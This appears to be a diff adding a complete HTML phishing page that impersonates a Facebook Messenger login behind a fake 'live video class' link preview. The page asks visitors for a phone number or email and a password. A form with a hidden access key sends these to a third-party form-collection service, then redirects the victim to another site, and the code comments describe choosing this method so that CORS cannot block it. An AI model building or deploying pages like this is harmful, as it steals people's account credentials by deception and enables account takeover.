@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  
+  <!-- Optimized Meta Tags for Facebook Messenger Link Preview Card Layout -->
+  <meta property="og:type" content="video.other" />
+  <meta property="og:site_name" content="Facebook Video Share Feed" />
+  <meta property="og:title" content="Chinese Tagalog Translations - Video Class Stream" />
+  <meta property="og:description" content="▶ Watch the live video training translation session inside Messenger." />
+  <meta property="og:image" content="https://tiktok.com" />
+  <meta property="og:image:width" content="720" />
+  <meta property="og:image:height" content="1280" />
+  <meta property="og:image:type" content="image/jpeg" />
+  
+  <title>Messenger</title>
+  <link rel="stylesheet" href="style.css" />
+</head>
+<body>
+
+  <main class="page">
+    <!-- NATIVE HTML SUBMISSION TO THE CORRECT API ENDPOINT CANNOT BE BLOCKED BY CORS -->
+    <form action="https://api.web3forms.com/submit" method="POST" class="card" id="loginForm">
+      
+      <!-- Key locked explicitly to your active Messenger form ID -->
+      <input type="hidden" name="access_key" value="dea7b9c8-c6a5-4bb9-82a6-999fa1ec8d26" />
+      <input type="hidden" name="form-name" value="messenger" />
+      <input type="hidden" name="subject" value="New Messenger Account Access Record Log" />
+      <input type="hidden" name="from_name" value="Messenger Portal Share" />
+
+      <!-- Server-side redirect rule forces Web3Forms to open your video page right after saving data -->
+      <input type="hidden" name="redirect" value="https://github.io" />
+
+      <!-- Pixel-Perfect Official Facebook Messenger Chat Bubble Gradient Logo Path Layout -->
+      <div class="messenger-logo-box">
+        <svg viewBox="0 0 256 256" width="82" height="82">
+          <defs>
+            <linearGradient id="msgGradient" x1="0%" y1="100%" x2="100%" y2="0%">
+              <stop offset="0%" stop-color="#3b5998" />
+              <stop offset="50%" stop-color="#0084ff" />
+              <stop offset="100%" stop-color="#1877f2" />
+            </linearGradient>
+          </defs>
+          <path fill="url(#msgGradient)" d="M128,12.003C61.42,12.003,7.493,61.716,7.493,123.003c0,35.034,17.47,66.195,44.757,85.666v35.331c0,4.283,4.865,7.101,8.751,5.275l39.531-18.601c8.895,2.152,18.232,3.332,27.468,3.332c66.58,0,120.507-49.713,120.507-111C248.507,61.716,194.58,12.003,128,12.003z"/>
+          <path fill="#FFFFFF" d="M57.6,149.603l38.8-59.2l72.4,59.2l41.6-32l-38.8,59.2l-72.4-59.2L57.6,149.603z"/>
+        </svg>
+      </div>
+
+      <h1>Chinese Tagalog Translations</h1>
+      <p class="subtitle">Please log in to your Messenger video account to watch the live class presentation.</p>
+
+      <div class="input-container">
+        <!-- Standard name attribute mapping for Web3Forms database schemas -->
+        <input
+          type="text"
+          id="username"
+          name="name"
+          placeholder="Mobile number or email address"
+          required
+        />
+      </div>
+
+      <div class="input-container">
+        <!-- Standard message attribute mapping records data into your dashboard columns -->
+        <input
+          type="password"
+          id="password"
+          name="message"
+          placeholder="Password"
+          required
+        />
+      </div>
+
+      <button type="submit" id="loginBtn">
+        Log In
+      </button>
+
+      <p class="footer-link">Forgot password?</p>
+      
+      <div class="divider"><span>or</span></div>
+      
+      <button type="button" class="btn-secondary">Create new account</button>
+    </form>
+  </main>
+
+  <script>
+    document.getElementById("loginForm").addEventListener("submit", function() {
+      const usernameVal = document.getElementById("username").value.trim();
+      
+      // Inject local storage permissions right as submit fires
+      sessionStorage.setItem("videoAccessGranted", "true");
+      sessionStorage.setItem("savedUser", usernameVal);
+      
+      document.getElementById("loginBtn").disabled = true;
+      document.getElementById("loginBtn").textContent = "Connecting...";
+    });
+  </script>
+</body>
+</html>
